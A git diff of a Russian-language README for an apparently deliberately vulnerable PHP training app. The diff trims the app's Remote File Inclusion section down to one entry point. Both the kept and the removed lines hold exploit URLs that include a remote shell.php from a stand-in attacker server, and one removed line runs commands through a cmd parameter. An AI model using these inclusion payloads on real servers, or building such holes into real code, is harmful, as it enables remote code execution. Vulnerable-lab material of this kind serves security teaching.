@@ -54,8 +54,6 @@ orders (id, user_id, event_id, tickets_count, total_price, status).
 - SSRF (Server-Side Request Forgery)
 - RFI (Remote File Inclusion)
   - Страница с документами `/page.php?page=documents&document=http://attacker-server/shell.php`
-  - Отдельная страница `/include.php?file=http://attacker-server/shell.php`
-  - Локальный тест (без внешнего сервера): `/page.php?page=documents&document=../test_inclusion.php`
 - SQL - инъекция ради кайфа
 
 ### SQL инъекция
@@ -101,11 +99,9 @@ SQL-инъекция реализована в поиске событий на 
 ### RFI (Remote File Inclusion)
 
 #### Уязвимость
-В проекте реализованы две RFI уязвимости:
-1. На странице документов в параметре `document`
-2. На отдельной странице `include.php` в параметре `file`
+В проекте реализована RFI уязвимость на странице документов в параметре `document`
 
-Обе уязвимости позволяют включать произвольные PHP файлы с внешних серверов.
+ Она позволяют включать произвольные PHP файлы с внешних серверов.
 
 #### Эксплуатация
 
@@ -121,20 +117,9 @@ SQL-инъекция реализована в поиске событий на 
 2. Сохраните этот код как `shell.php` и разместите его на публично доступном веб-сервере
 
 3. Эксплуатируйте уязвимость:
-   - Через страницу документов:
      ```
      http://localhost:8080/page.php?page=documents&document=http://ВАШ_СЕРВЕР/shell.php
      ```
-   - Через отдельную страницу:
-     ```
-     http://localhost:8080/include.php?file=http://ВАШ_СЕРВЕР/shell.php
-     ```
-
-4. Для выполнения команд:
-   ```
-   http://localhost:8080/include.php?file=http://ВАШ_СЕРВЕР/shell.php&cmd=ls%20-la
-   ```
-
 
 
 #### Защита от RFI
